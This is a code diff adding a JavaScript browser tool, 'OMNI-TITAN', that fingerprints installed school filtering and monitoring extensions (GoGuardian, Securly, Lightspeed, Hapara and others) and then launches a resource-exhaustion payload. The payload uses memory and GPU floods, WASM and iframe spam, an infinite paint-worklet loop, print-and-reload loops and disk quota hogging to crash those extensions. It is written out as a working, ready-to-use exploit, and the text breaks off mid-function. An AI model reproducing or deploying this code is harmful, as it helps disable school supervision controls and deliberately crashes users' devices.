+        "Securly (Alt 3)": "chrome-extension://lcgajdcbmhepemmlpemkkpgagieehmjp/fonts/Metropolis.css",
+        "Securly (Alt 4)": "chrome-extension://kfiocjonplkilcjfgabfngiddebalkod/fonts/Metropolis.css",
+        "Securly Classroom": "chrome-extension://jfbecfmiegcjddenjhlbhlikcbfmnafd/notfound.html",
+        "Securly Classroom Alt": "chrome-extension://hkobaiihndnbfhbkmjjfbdimfbdcppdh/notfound.html",
+        "GoGuardian": "chrome-extension://haldlgldplgnggkjaafhelgiaglafanh/icons/enabled-dark-128.png",
+        "GoGuardian (Blocker)": "chrome-extension://haldlgldplgnggkjaafhelgiaglafanh/blocked.html",
+        "GoGuardian Teacher": "chrome-extension://baleiojnjpgeojohhhfbichcodgljmnj/blocked.html",
+        "Linewize": "chrome-extension://ddfbkhpmcdbciejenfcolaaiebnjcbfc/background/assets/pages/default-blocked.html",
+        "Linewize Filter Chat": "chrome-extension://ifinpabiejbjobcphhaomiifjibpkjlf/chat/assets/imgs/pendo.png",
+        "Blocksi": "chrome-extension://ghlpmldmjjhmdgmneoaibbegkjjbonbk/images/icons/yt-denied.png",
+        "FortiGuard": "chrome-extension://igbgpehnbmhgdgjbhkkpedommgmfbeao/youtube_injection.js",
+        "Cisco Umbrella (v1)": "chrome-extension://jcdhmojfecjfmbdpchihbeilohgnbdci/blocked.html",
+        "Cisco Security (v2)": "chrome-extension://jgnjaoilojahgagddnkeankieagghabk/_locales/ja/messages.json",
+        "ContentKeeper": "chrome-extension://jdogphakondfdmcanpapfahkdomaicfa/img/ckauth19x.png",
+        "CK-Authenticator G3": "chrome-extension://odoanpnonilogofggaohhkdkdgbhdljp/img/ckauth19x.png",
+        "Hapara (Highlights)": "chrome-extension://aceopacgaepdcelohobicpffbbejnfac/blocked.html",
+        "Hapara (Interact)": "chrome-extension://kbohafcopfpigkjdimdcdgenlhkmhbnc/blocked.html",
+        "Hapara (Filter)": "chrome-extension://hpamladjhjimikgajbgjmcopoejbpnfp/blocked.html",
+        "iboss Cloud": "chrome-extension://kmffehbidlalibfeklaefnckpidbodff/restricted.html",
+        "Lightspeed Filter 1": "chrome-extension://adkcpkpghahmbopkjchobieckeoaoeem/blocked-image-search.png",
+        "Lightspeed Filter 2": "chrome-extension://ehnniokiiebpinnfegpkdlcamgdcaaje/blocked.png",
+        "Lightspeed Insight": "chrome-extension://njdniclgegijdcdliklgieicanpmcngj/js/speed_test.js",
+        "Lightspeed Alert": "chrome-extension://ijmiopojbbpfnaobejkkjpcdipbijgcd/icon.png",
+        "Lightspeed Class (Old)": "chrome-extension://kkbmdgjggcdajckdlbngdjonpchpaiea/assets/icon-classroom-128.png",
+        "Lightspeed Class (New)": "chrome-extension://oabgjilkcpjhblbghejemfighgjhecjl/assets/icon-classroom-128.png",
+        "InterCLASS": "chrome-extension://jbddgjglgkkneonnineaohdhabjbgopi/pages/message-page.html",
+        "InterSafe Gateway": "chrome-extension://ecjoghccnjlodjlmkgmnbnkdcbnjgden/resources/options.js",
+        "LoiLo Filter": "chrome-extension://pabjlbjcgldndnpjnokjakbdofjgnfia/image/allow_icon/shield_green_128x128.png",
+        "Gopher Buddy": "chrome-extension://cgbbbjmgdpnifijconhamggjehlamcif/images/gopher-buddy_128x128_color.png",
+        "IMTLazarus": "chrome-extension://cgigopjakkeclhggchgnhmpmhghcbnaf/models/model.json",
+        "Impero Backdrop": "chrome-extension://jjpmjccpemllnmgiaojaocgnakpmfgjg/licenses.html",
+        "Mobile Guardian": "chrome-extension://fgmafhdohjkdhfaacgbgclmfgkgokgmb/block.html",
+        "NetSupport School": "chrome-extension://gcjpefhffmcgplgklffgbebganmhffje/_locales/lt/messages.json",
+        "Classroom.cloud": "chrome-extension://mpkdoimpgkhjcicmhmlmgboelebflpla/_locales/lt/messages.json",
+        "Lockdown Browser": "chrome-extension://fogjeanjfbiombghnmkmmophfeccjdki/manifest.json",
+        "LockDown AP Edition": "chrome-extension://djpknfecbncogekjnjppojlaipeobkmo/assets/images/icon_128.png",
+        "Borderless Class 1": "chrome-extension://kdpgkligilplaanoablcpjahjjeghcl/pages/blockPage.html",
+        "Borderless Class 2": "chrome-extension://apchgbgnimojffnkddiigiekiooeieno/pages/blockPage.html",
+        "Lugus School": "chrome-extension://eoobggamkobbcpiojefejfglbfcacgca/assets/images/icon_128.png",
+        "No-Direct-IP": "chrome-extension://hacaeeoapmdgmhifjcgbblcobgnmceff/icons/block.png",
+        "Blocker 1": "chrome-extension://bnomihcieoaiananeljknpehjhebcipn/res/icon128.png",
+        "Blocker 2": "chrome-extension://jinjaccalgkegednnccohejagnlnfdag/icon128.png"
+    };
+
+    // --- CORE ARCHITECTURE ---
+    const OMNI = {
+        STATE: {
+            db: {}, // detected targets
+            sel: new Set(), // user selected
+            wd: {}, // watchdogs
+            mode: false, // select mode
+            c2hive: null, 
+            c2bus: null
+        },
+
+        HW: {
+            r: navigator.deviceMemory || 4,
+            c: navigator.hardwareConcurrency || 4,
+            get cap() { return Math.ceil(Math.min((this.r * 2000) + (this.c * 500), 20000)); } // Aggressive scaling
+        },
+
+        UI: {
+            log(m, t='info') {
+                const term = document.getElementById('term-out');
+                if(!term) return;
+                const d = document.createElement('div');
+                d.className = 'log-line';
+                const time = new Date().toLocaleTimeString('en-US', {hour12:false, hour:'2-digit', minute:'2-digit', second:'2-digit', fractionalSecondDigits:3});
+                
+                let tCls = 't-sys', tTxt = 'SYS', mCls = '';
+                if(t==='ok') { tCls='t-ok'; tTxt='OK '; mCls='m-ok'; }
+                if(t==='war') { tCls='t-wrn'; tTxt='WRN'; mCls='m-wrn'; }
+                if(t==='err') { tCls='t-err'; tTxt='ERR'; mCls='m-err'; }
+
+                d.innerHTML = `<span class="l-time">[${time}]</span><span class="l-tag ${tCls}">${tTxt}</span><span class="l-msg ${mCls}">${m}</span>`;
+                term.prepend(d);
+                if(term.childElementCount > 100) term.lastChild.remove();
+            },
+            tab(id, el) {
+                document.querySelectorAll('.view-pane').forEach(e=>e.classList.remove('active'));
+                document.querySelectorAll('.nav-item').forEach(e=>e.classList.remove('active'));
+                document.getElementById(id).classList.add('active');
+                el.classList.add('active');
+                const t = {'v-dash':'Active Surveillance Threats', 'v-rad':'Radar Scan & Registry', 'v-mat':'Singularity Matrix Configuration', 'v-tls':'System Admin & Bypasses'};
+                document.getElementById('page-title').innerHTML = t[id];
+            },
+            card(cid, n, u, s) {
+                const con = document.getElementById(cid);
+                const c = document.createElement('div');
+                const isDet = (s==='detected');
+                c.className = `card ${isDet ? 'vuln' : 'ghost'} ${OMNI.STATE.sel.has(u) ? 'selected' : ''}`;
+                c.onclick = () => OMNI.SYSTEM.clk(u, c);
+
+                const exId = u.split('//')[1].split('/')[0];
+                const av = `https://ui-avatars.com/api/?name=${n.substring(0,3)}&background=random&color=fff&size=50&bold=true`;
+                let bCls = isDet ? 'b-vuln' : 'b-ghost';
+                let bTxt = isDet ? 'VULNERABLE' : 'UNINSTALLED';
+                if(s==='frozen') { bCls = 'b-dead'; bTxt = 'NEUTRALIZED'; }
+
+                c.innerHTML = `
+                    <div class="c-head">
+                        <img src="${av}" class="c-icon" draggable="false">
+                        <div class="c-info">
+                            <div class="c-title">${n}</div>
+                            <div class="c-id">${exId}</div>
+                        </div>
+                    </div>
+                    <div class="badge-row">
+                        <span class="badge ${bCls}">${bTxt}</span>
+                        ${isDet ? `<div class="wd-tog ${OMNI.STATE.wd[u] ? 'on' : ''}" onclick="event.stopPropagation(); OMNI.SYSTEM.dog('${n}','${u}')">W-DOG <div class="wd-dot"></div></div>` : ''}
+                    </div>
+                `;
+                con.appendChild(c);
+            },
+            act() {
+                const b = document.getElementById('action-bar');
+                const s = OMNI.STATE.sel.size;
+                if(s > 0 && OMNI.STATE.mode) {
+                    b.classList.add('show');
+                    document.getElementById('ab-count').innerText = `${s} TARGETS LOCKED`;
+                } else {
+                    b.classList.remove('show');
+                }
+            },
+            addCust() {
+                const n = document.getElementById('c-name').value;
+                const u = document.getElementById('c-url').value;
+                if(!n || !u) { this.log('Invalid custom parameters.', 'war'); return; }
+                DB_TARGETS[n] = u;
+                this.log(`Manual Override: Target [${n}] injected into database.`, 'ok');
+                OMNI.SYSTEM.scan();
+            }
+        },
+
+        DETECTOR: {
+            async ping(url) {
+                // Heuristic Layer 1: Fast Opaque Fetch
+                try {
+                    const ac = new AbortController();
+                    const i = setTimeout(()=>ac.abort(), 200);
+                    const r = await fetch(url, {signal:ac.signal, mode:'no-cors', cache:'no-cache'});
+                    clearTimeout(i);
+                    if(r.type==='opaque' || r.ok) return true;
+                } catch(e){}
+
+                // Heuristic Layer 2: Image Render Crash
+                const imgCheck = await new Promise(res=>{
+                    const im = new Image();
+                    const t = setTimeout(()=>res(false), 250);
+                    im.onload = ()=>{clearTimeout(t); res(true);};
+                    im.onerror = ()=>{clearTimeout(t); res(true);}; // Resource exists, but isn't an image
+                    im.src = url;
+                });
+                if(imgCheck) return true;
+
+                // Heuristic Layer 3: IFrame Sandbox Timing
+                return new Promise(res=>{
+                    const s = performance.now();
+                    const f = document.createElement('iframe');
+                    f.style.cssText = 'position:absolute;width:1px;height:1px;opacity:0';
+                    const t = setTimeout(()=>{f.remove(); res(false);}, 350);
+                    f.onload = () => {
+                        clearTimeout(t); f.remove();
+                        res((performance.now() - s) < 280); // Fast load = local
+                    };
+                    f.onerror = f.onload; // Same logic
+                    document.body.appendChild(f);
+                    f.src = url;
+                });
+            }
+        },
+
+        PAYLOAD: {
+            // Generates an SVG string that hurts the renderer
+            svg() {
+                const s = `<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%"><filter id="f"><feTurbulence type="fractalNoise" baseFrequency="1.5" numOctaves="20" stitchTiles="stitch"/><feColorMatrix type="hueRotate" values="180"/><feGaussianBlur stdDeviation="5"/></filter><rect width="100%" height="100%" filter="url(#f)" opacity="0.9"/><circle cx="50" cy="50" r="40" fill="red"/></svg>`;
+                return URL.createObjectURL(new Blob([s], {type:"image/svg+xml"}));
+            },
+            
+            // Build the ultimate HTML C2 Payload
+            build(u, c) {
+                return `
+<!DOCTYPE html>
+<html><head><title>OBLITERATE</title>
+<style>body{background:#000;color:#f00;font-family:monospace;overflow:hidden;margin:0} iframe{position:absolute;width:1px;height:1px;opacity:0.01;pointer-events:none;z-index:-1;} .fb{position:fixed;top:0;left:0;width:100%;height:100%;background:#fff;z-index:999;animation:s 0.05s infinite;display:none} @keyframes s{0%{opacity:1}50%{opacity:0}100%{opacity:1}}</style>
+</head><body><div id="L">INITIATING SINGULARITY MATRIX...</div><div id="fb" class="fb"></div>
+<script>
+    const C = ${JSON.stringify(c)}; const U = ${JSON.stringify(u)}; const L = document.getElementById('L');
+    const log = (m) => { L.innerHTML += "<br>> " + m; };
+
+    // VEC 1: C2 Broadcast Saturation (V129+ Target)
+    if(C.bc) {
+        log("[+] Engaging BroadcastChannel Saturator.");
+        try {
+            const bc = new BroadcastChannel('omni_c2');
+            const hg = new Uint8Array(1024 * 1024 * 6).fill(0xff); // 6MB payload
+            setInterval(() => { try { for(let i=0;i<8;i++) bc.postMessage({c:'DIE',b:hg}); }catch(e){} }, 5);
+        }catch(e){}
+    }
+
+    // VEC 2: WASM Compiler Bomb
+    if(C.ws) {
+        log("[+] Firing WASM Compilers.");
+        const wb = new Uint8Array([0,0x61,0x73,0x6d,1,0,0,0,5,6,1,0,1,0x80,0x80,4]);
+        setInterval(() => { try{WebAssembly.instantiate(wb);}catch(e){} }, 5);
+    }
+
+    // VEC 3: GPU WebGL Context Loss Loop
+    if(C.gp) {
+        log("[+] Shredding GPU Contexts.");
+        try {
+            const cv=document.createElement('canvas'); const g=cv.getContext('webgl',{preserveDrawingBuffer:true}); const e=g.getExtension('WEBGL_lose_context');
+            setInterval(()=>{ g.bufferData(g.ARRAY_BUFFER,new Float32Array(800000),g.STATIC_DRAW); g.drawArrays(g.POINTS,0,80000); if(Math.random()>0.85 && e)e.loseContext(); },10);
+        }catch(e){}
+    }
+
+    // VEC 4: ArrayBuffer RAM Flood
+    if(C.rm) {
+        log("[+] Flooding Memory Allocator.");
+        const a=[]; setInterval(()=>{try{a.push(new Uint8Array(25*1024*1024).fill(1));}catch(e){}}, 10);
+    }
+
+    // VEC 5: IPC Message Ports
+    if(C.ip) {
+        log("[+] Jamming IPC Channels.");
+        setInterval(()=>{ for(let i=0;i<100;i++){const mc=new MessageChannel();mc.port1.postMessage("T",[mc.port2]);} },2);
+    }
+
+    // VEC 6: CSS Houdini Thread Lock
+    if(C.cs) {
+        log("[+] Locking Paint Thread.");
+        try{
+            const cd="registerPaint('c',class{paint(){while(true){}}});";
+            const url=URL.createObjectURL(new Blob([cd],{type:'text/javascript'}));
+            CSS.paintWorklet.addModule(url).then(()=>{
+                const d=document.createElement('div');d.style.cssText="width:100%;height:100%;position:fixed;background:paint(c);";document.body.appendChild(d);
+            });
+        }catch(e){}
+    }
+
+    // VEC 7: History Fast-Push
+    if(C.hs) { setInterval(()=>{try{history.pushState({},"","#"+Math.random());}catch(e){}},0); }
+    // VEC 8: Audio Threads
+    if(C.au) { try{ const ax=new window.AudioContext(); setInterval(()=>{const o=ax.createOscillator();o.connect(ax.createGain());o.start();},10); }catch(e){} }
+    // VEC 9: DOM Flashbang
+    if(C.dm) { document.getElementById('fb').style.display='block'; setInterval(()=>{document.body.style.width=(Math.random()*100)+'%'}, 5); }
+    // VEC 10: Net Jammer
+    if(C.nt) { setInterval(()=>{for(let i=0;i<20;i++)fetch("https://google.com/favicon.ico?"+Math.random(),{mode:'no-cors',cache:'no-store'}).catch(()=>{});}, 10); }
+
+    // CORE: IFrame Spooler (LTMEAT Base)
+    async function exec() {
+        log("[!] Spawning " + C.c + " ghost frames...");
+        const fg = document.createDocumentFragment();
+        const p =[];
+        for(let i=0; i<C.c; i++) {
+            const f = document.createElement('iframe');
+            // Interleave heavy SVGs with Target Extensions
+            f.src = (C.b && i%5===0) ? C.b : U[i % U.length];
+            p.push(new Promise(r=>{f.onload=r;f.onerror=r;}));
+            fg.appendChild(f);
+        }
+        document.body.appendChild(fg);
+        log("[+] SYNCING RENDER THREADS...");
+        await Promise.all(p);
+
+        if(C.pr) {
+            setTimeout(()=>{
+                log("[!] TRIGGERING KERNEL PANIC.");
+                window.print();
+                // Hard Persistence loop
+                setInterval(()=>{window.print(); location.reload();}, 1000);
+            }, 100);
+        }
+    }
+    exec();
+<\/script></body></html>`;
+            },
+            
+            fire(uArr, quiet=false) {
+                const getId = (id) => document.getElementById(id).checked;
+                const c = {
+                    urls: uArr, c: document.getElementById('r-inp').value,
+                    pr: getId('v-prt'), gp: getId('v-gpu'), cs: getId('v-css'), rm: getId('v-ram'),
+                    dm: getId('v-dom'), wsm: getId('v-wsm'), ip: getId('v-ipc'), idx: getId('v-idx'),
+                    bc: getId('v-bca'), cl: getId('v-clu'), hs: getId('v-hist') || false, 
+                    nt: getId('v-net') || false, au: getId('v-audio') || false,
+                    b: this.svg()
+                };
+
+                OMNI.UI.log(`Deploying Payload to ${uArr.length} Targets. Configuration OK.`, 'war');
+
+                // Native IndexedDB Disk Hog execution (Main Origin)
+                if(c.idx && !quiet) {
+                    try{
+                        const db = indexedDB.open("OMNI_QUOTA_HOG", 1);
+                        db.onupgradeneeded = e => e.target.result.createObjectStore("j");
+                        db.onsuccess = e => {
+                            const s = e.target.result.transaction(["j"],"readwrite").objectStore("j");
+                            const tr = new Uint8Array(60*1024*1024).fill(0xff); // 60mb allocations
+                            const lp = (i)=>{s.put(tr,i);setTimeout(()=>lp(i+1),50);}; lp(0);
+                        };
+                        OMNI.UI.log("[+] Local Storage Quota Exhaustion Activated.", 'ok');
+                    }catch(e){}
+                }
+
+                const str = this.build(uArr, c);
+                const bUrl = URL.createObjectURL(new Blob([str], {type: 'text/html'}));
+
+                if(quiet) {
+                    // Watchdog silent kill
+                    const w = window.open(bUrl, `wd_${Math.random()}`, `width=5,height=5,left=-999,top=-999`);
+                    setTimeout(() => { try{w.close();}catch(e){} }, 1000);
+                } else if(c.cl) {
+                    // Cluster Bomb (V129+ Bypass via multiple blob origins)
+                    const ps =["left=0,top=0", "left=9999,top=0", "left=0,top=9999", "left=9999,top=9999"];
+                    ps.forEach((p, i) => {
+                        setTimeout(()=>window.open(bUrl, `cx_${i}`, `width=300,height=300,${p}`), i*150);
+                    });
+                    OMNI.UI.log("[!] CLUSTER PAYLOADS DISPATCHED. BRACE FOR PANIC.", "err");
+                } else {
+                    const w = window.open(bUrl, "_blank");
+                    if(!w) { OMNI.UI.log("POPUP BLOCKED. EXPLOIT FAILED.", "err"); alert("ENABLE POPUPS"); }
+                }
+
+                // Visual freeze indicator
+                uArr.forEach(url=>{
+                    document.querySelectorAll('.card').forEach(cd=>{
+                        if(cd.innerHTML.includes(url)) {
+                            cd.classList.remove('vuln'); cd.classList.add('dead');
+                            const b = cd.querySelector('.badge');
+                            if(b) { b.className='badge b-dead'; b.innerText='NEUTRALIZED'; }
+                        }
+                    });
+                });
+            }
+        },
+
+        SYSTEM: {
+            async init() {
+                OMNI.UI.log("OMNI-TITAN KERNEL ENGAGED.", "ok");
+                const h = OMNI.HW;
+                document.getElementById('st-core').innerText = h.c;
+                document.getElementById('st-mem').innerText = `${h.r} GB`;
+                
+                const c = h.cap;
+                document.getElementById('r-inp').max = c * 1.5;
+                document.getElementById('r-inp').value = c;
+                document.getElementById('r-val').innerText = c;
+                document.getElementById('stat-cap').innerText = c;
+
+                // Establish C2 Hive
+                if(window.SharedWorker) {
+                    try{
+                        const sb = new Blob([`onconnect=function(e){e.ports[0].onmessage=function(){e.ports[0].postMessage("K");}}`],{type:'application/javascript'});
+                        OMNI.STATE.c2hive = new SharedWorker(URL.createObjectURL(sb));
+                        OMNI.STATE.c2hive.port.start();
+                        document.getElementById('st-hive').innerText = "LINKED";
+                        document.getElementById('st-hive').style.color = "var(--success)";
+                        OMNI.UI.log("SharedWorker C2 Hive Active.", "ok");
+                    }catch(e){ document.getElementById('st-hive').innerText = "BLOCKED"; document.getElementById('st-hive').style.color = "var(--danger)"; }
+                }
+                try { OMNI.STATE.c2bus = new BroadcastChannel('omni_c2'); }catch(e){}
+                
+                // ChromeOS Version Warning
+                if((navigator.userAgent.match(/Chrome\/(\d+)/)?.[1]||0) >= 129) {
+                    OMNI.UI.log("WARNING: ChromeOS v129+ detected. Cluster Delivery & C2 Saturation required.", "err");
+                }
+
+                OMNI.UI.tab('v-dash', document.querySelector('.nav-item'));
+                await this.scan();
+                this.scanSW();
+            },
+
+            async scan() {
+                OMNI.UI.log("Executing Layer-3 Heuristic Radar Sweep...");
+                OMNI.STATE.db = {};
+                let f = 0;
+                document.getElementById('grid-all').innerHTML = '';
+                document.getElementById('grid-active').innerHTML = '';
+
+                const rp = Object.entries(DB_TARGETS).map(async ([n, u]) => {
+                    const ex = await OMNI.DETECTOR.ping(u);
+                    if(ex) { OMNI.STATE.db[n] = u; f++; }
+                    OMNI.UI.card('grid-all', n, u, ex ? 'detected':'ghost');
+                    if(ex) OMNI.UI.card('grid-active', n, u, 'detected');
+                });
+                await Promise.all(rp);
+                if(f===0) document.getElementById('grid-active').innerHTML = '<div style="color:var(--text-d); grid-column:1/-1;">No Vulnerable Entities Located on Current Origin.</div>';
+                OMNI.UI.log(`Sweep Concluded. ${f} Targets Vulnerable.`, f>0?'war':'info');
+            },
+
+            toggleMode() {
+                OMNI.STATE.mode = !OMNI.STATE.mode;
+                OMNI.STATE.sel.clear();
+                const b = document.getElementById('btn-sel');
+                if(OMNI.STATE.mode) {
+                    b.style.borderColor = 'var(--danger)'; b.style.color = 'var(--danger)'; b.style.boxShadow = '0 0 10px rgba(255,0,85,0.3)';
+                    OMNI.UI.log("Target Lock Mode: ENGAGED.", "war");
+                } else {
+                    b.style.cssText = '';
+                    document.querySelectorAll('.card').forEach(c=>c.classList.remove('selected'));
+                    OMNI.UI.log("Target Lock 
